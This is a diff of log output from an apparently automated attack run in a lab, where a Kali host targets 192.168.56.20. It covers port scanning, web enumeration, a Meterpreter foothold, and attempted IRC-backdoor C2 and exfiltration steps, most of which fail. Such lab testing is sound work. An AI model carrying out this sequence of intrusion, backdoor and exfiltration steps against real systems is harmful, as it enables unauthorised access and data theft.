@@ -1,4 +1,42 @@
-[rsh kali try 1 rc=255: Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.]
-Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.
 [sudo] password for kali: === 4.1 reconnaissance ===
-Timeout, server 127.0.0.1 not responding.
+open ports found: 14
+21/tcp    open  ftp
+22/tcp    open  ssh
+80/tcp    open  http
+111/tcp   open  rpcbind
+139/tcp   open  netbios-ssn
+445/tcp   open  microsoft-ds
+631/tcp   open  ipp
+3306/tcp  open  mysql
+3500/tcp  open  rtmp-port
+6667/tcp  open  irc
+6697/tcp  open  ircs-u
+8067/tcp  open  infi-async
+8080/tcp  open  http-proxy
+57425/tcp open  unknown
+=== 4.2 web enumeration ===
+nikto rc=0
+nikto findings: 0
+=== 4.3 vulnerability scan with auxiliary modules ===
+resource (/tmp/p4/scan.rc)> use auxiliary/scanner/ftp/anonymous
+[-] Failed to load module: auxiliary/scanner/ftp/anonymous
+=== 4.4 initial foothold ===
+[*] Exploit completed, but no session was created.
+[*] Sending stage (1079144 bytes) to 192.168.56.20
+[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:45412) at 2026-12-26 08:15:08 -0500
+foothold sessions: 1
+=== 4.5 post exploitation ===
+resource (/tmp/p4/post.rc)> sessions -l
+Active sessions
+No active sessions.
+=== 4.6 persistent C2 channel ===
+[*] 192.168.56.20:6697 - Sending IRC backdoor command
+[*] Exploit completed, but no session was created.
+beacon connections observed on the attacker:
+0
+beacon file on the attacker: 0 bytes
+=== 4.7 exfiltration simulation ===
+[*] 192.168.56.20:6697 - Sending IRC backdoor command
+[*] Exploit completed, but no session was created.
+received on the attacker: 0 bytes
+=== END PART 4 ===
